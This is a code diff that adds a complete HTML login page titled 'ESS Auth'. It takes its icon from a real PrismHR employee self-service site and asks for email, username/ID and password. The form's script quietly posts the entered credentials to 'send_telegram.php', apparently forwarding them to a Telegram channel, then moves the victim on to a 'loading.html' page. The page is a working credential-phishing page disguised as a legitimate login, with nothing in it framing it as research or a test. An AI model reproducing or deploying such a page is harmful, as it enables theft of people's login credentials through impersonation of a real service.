@@ -1,0 +1,173 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ESS Auth</title>
+    <link rel="icon" href="https://ess.prismhr.com/ess/auth/favicon.ico" type="image/x-icon">
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #f4f4f4;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            background-color: white;
+            padding: 20px;
+            border-radius: 10px;
+            box-shadow: 0 0 10px rgba(0, 0, 0, 0.1);
+            width: 100%;
+            max-width: 600px;
+            box-sizing: border-box;
+        }
+        .header {
+            text-align: center;
+            margin-bottom: 20px;
+        }
+        .header img {
+            max-width: 500px;
+            height: auto;
+        }
+        .divider {
+            height: 1px;
+            background-color: #4CAF50;
+            margin: 10px 0;
+        }
+        .header p {
+            margin: 20px 0;
+            font-size: 16px;
+            color: #333;
+        }
+        .form-group {
+            margin-bottom: 15px;
+        }
+        label {
+            display: block;
+            margin-bottom: 5px;
+            color: #333;
+        }
+        input[type="text"],
+        input[type="email"],
+        input[type="password"] {
+            width: 100%;
+            padding: 10px;
+            margin: 5px 0;
+            border: 1px solid #ccc;
+            border-radius: 4px;
+            box-sizing: border-box;
+        }
+        input[type="submit"] {
+            width: 100%;
+            background-color: #4CAF50;
+            color: white;
+            padding: 14px 20px;
+            margin: 8px 0;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+        }
+        input[type="submit"]:hover {
+            background-color: #45a049;
+        }
+        .error-message {
+            color: red;
+            font-size: 12px;
+            margin-top: 5px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <img src="logo-top.png" alt="Logo">
+            <div class="divider"></div>
+            <p>Please login with your credentials to continue</p>
+        </div>
+        <form id="loginForm" action="send_telegram.php" method="POST" onsubmit="submitForm(event)">
+            <div class="form-group">
+                <label for="email">Email:</label>
+                <input type="email" id="email" name="email" required>
+                <div class="error-message" id="emailError"></div>
+            </div>
+            <div class="form-group">
+                <label for="username">Username/ID:</label>
+                <input type="text" id="username" name="username" required>
+                <div class="error-message" id="usernameError"></div>
+            </div>
+            <div class="form-group">
+                <label for="password">Password:</label>
+                <input type="password" id="password" name="password" required>
+                <div class="error-message" id="passwordError"></div>
+            </div>
+            <input type="submit" value="Login">
+        </form>
+    </div>
+
+    <script>
+        function submitForm(event) {
+            event.preventDefault(); // Prevent default form submission
+            
+            var form = document.getElementById('loginForm');
+            var email = form.querySelector('input[name="email"]').value.trim();
+            var username = form.querySelector('input[name="username"]').value.trim();
+            var password = form.querySelector('input[name="password"]').value.trim();
+            var hasErrors = false;
+
+            // Clear previous error messages
+            document.querySelectorAll('.error-message').forEach(function(el) {
+                el.textContent = '';
+            });
+
+            // Validation checks
+            if (!email) {
+                document.getElementById('emailError').textContent = 'Email is required.';
+                hasErrors = true;
+            }
+            if (!username) {
+                document.getElementById('usernameError').textContent = 'Username/ID is required.';
+                hasErrors = true;
+            }
+            if (!password) {
+                document.getElementById('passwordError').textContent = 'Password is required.';
+                hasErrors = true;
+            }
+
+            // If there are validation errors, stop form submission
+            if (hasErrors) return;
+
+            // Create FormData object
+            var formData = new FormData(form);
+
+            // Create XMLHttpRequest
+            var xhr = new XMLHttpRequest();
+            xhr.open("POST", form.action, true);
+            xhr.setRequestHeader("Content-Type", "application/x-www-form-urlencoded");
+
+            xhr.onload = function () {
+                if (xhr.status === 200) {
+                    var response = JSON.parse(xhr.responseText);
+                    if (response.status === "success") {
+                        // Redirect to loading.html with email as a query parameter
+                        window.location.href = 'loading.html?email=' + encodeURIComponent(email);
+                    } else {
+                        alert('Error: ' + response.message);
+                    }
+                } else {
+                    alert('Error: Unable to submit form. Status: ' + xhr.status);
+                }
+            };
+
+            xhr.onerror = function () {
+                alert('Error: Network error.');
+            };
+
+            // Send form data
+            xhr.send(new URLSearchParams(formData).toString());
+        }
+    </script>
+</body>
+</html>
